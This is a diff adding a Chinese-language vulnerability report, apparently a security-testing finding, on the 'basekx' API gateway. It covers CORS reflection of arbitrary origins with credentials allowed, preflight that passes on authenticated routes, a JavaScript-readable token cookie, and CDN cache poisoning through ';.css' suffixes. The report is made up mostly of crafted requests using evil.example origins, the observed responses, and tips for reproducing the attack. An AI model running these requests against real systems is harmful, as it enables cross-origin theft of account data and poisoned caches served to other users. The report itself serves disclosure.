@@ -1,0 +1,84 @@
+# basekx API 网关 CORS 任意 Origin 反射 + ACAC:true（含 Vary 不生效的缓存投毒）
+
+## 前置
+- 无需账号即可完成服务端语义验证
+- 必须 `curl --noproxy '*'` 直连（走记录代理会剥离/改写 CORS 头）
+- 端到端读取已登录数据需受害者在同一浏览器已登录 basekx（token Cookie 位于 .basekx.com，SameSite=None; Secure）
+
+## 1) 反射 + 允许凭据
+GET /pro/p/app/conf HTTP/1.1
+Host: www.basekx.com
+Origin: https://evil.example
+
+→ 200 OK
+Access-Control-Allow-Origin: https://evil.example
+Access-Control-Allow-Credentials: true
+Access-Control-Expose-Headers: Set-Cookie
+Vary: Origin
+
+## 2) 无 Origin 白名单
+- `Origin: null` → `Access-Control-Allow-Origin: null` + ACAC:true
+- `Origin: https://www.basekx.com.evil.example` → 逐字回显
+- `Origin: https://attacker.test` → 逐字回显
+
+## 3) 预检在鉴权路由上也放行
+OPTIONS /pro/u/user/infos HTTP/1.1
+Host: www.basekx.com
+Origin: https://evil.example
+Access-Control-Request-Method: DELETE
+Access-Control-Request-Headers: authorization,content-type
+
+→ 200 OK
+Access-Control-Allow-Origin: https://evil.example
+Access-Control-Allow-Credentials: true
+Access-Control-Allow-Headers: authorization, content-type
+Access-Control-Allow-Methods: DELETE
+
+CORS 头是全局过滤器：无 token 时 /pro/u/user/infos、/futures/fapi/user/v1/account/info 返回 403 空体，但同样带 ACAO 反射与 ACAC:true。
+
+## 4) 凭据形态（前端源码）
+main.<hash>.chunk.js：
+- `Authorization = store.get("token")`
+- `setSharedCookie("token", e)` → `token=<JWT>; path=/; domain=.basekx.com; secure; SameSite=None`
+→ 非 HttpOnly（JS 可读），SameSite=None（跨站随请求发送）
+
+## 5) 缓存层不按 Vary 分键（ACAO 污染）
+GET /pro/p/banner/list;.css?cb=cors<rand>
+Origin: https://evil1.example
+→ 200，ACAO: https://evil1.example，X-Cache: UPDATING
+
+sleep 12 后同一 URL：
+Origin: https://victim2.example
+→ 200，Age: 13，X-Cache: HIT，ACAO: https://evil1.example（错误 Origin 被缓存返回）
+不带 Origin 的请求同样收到 ACAO: evil1。
+在 /pro/p/app/conf;.css 复现（3 轮中 2 轮返回污染 ACAO，HIT Age 11/32）。
+
+## 6) Accept-Encoding 污染（空响应）
+GET /pro/p/app/conf;.css?cb=gz<rand>
+Accept-Encoding: gzip
+→ 200，Content-Encoding: gzip，Content-Length: 1332，magic 1f8b0800
+
+sleep 13 后同一 URL 不带 Accept-Encoding：
+→ 200，X-Cache: HIT，Age: 14，Content-Length: 0（空 body；两次独立复现）
+gzip 客户端再次请求仍拿 1332B。
+
+## 7) 鉴权路由预检被缓存
+OPTIONS /pro/u/user/infos;.css?cb=<rand>
+Origin: https://evil1.example
+Access-Control-Request-Method: GET
+Access-Control-Request-Headers: authorization
+
+→ 1st 200 + ACAO evil1 + ACAC true + X-Cache: UPDATING；重复 → HIT Age 13 同头
+随后 GET 同 URL → 403（缓存按方法键控，未跨方法串响应）
+
+## 判据与边界
+- 服务端 CORS 语义层完整成立（任意 Origin + 凭据 + 预检放行）
+- 端到端读取真实账户 JSON 需有效会话；本次无有效测试账号（GeeTest judgeToken 拦截），故未完成端到端取证
+- 若网关仅认 Authorization 头而不读 token Cookie，则该缺陷对已登录数据的影响降级；但前端同时写入 SameSite=None 的 token Cookie，高度疑似后端也读取
+- X-Forwarded-Host/X-Host/X-Forwarded-Scheme/X-Forwarded-Port/X-Original-URL/X-Rewrite-URL/Forwarded 均未反射进缓存响应或 Location（排除该投毒向）
+
+## 失败时的常见原因
+- 完全无 ACAO：请求经记录代理被剥离，改 --noproxy '*'
+- ACAO 只回同站：目标配置了 Origin 白名单，本条不适用
+- 预检 403：网关对鉴权路由的 OPTIONS 单独拦截
+- 缓存头显示 MISS/BYPASS：该 URL 不在 CDN 缓存范围，换带静态后缀（;.css）的路径
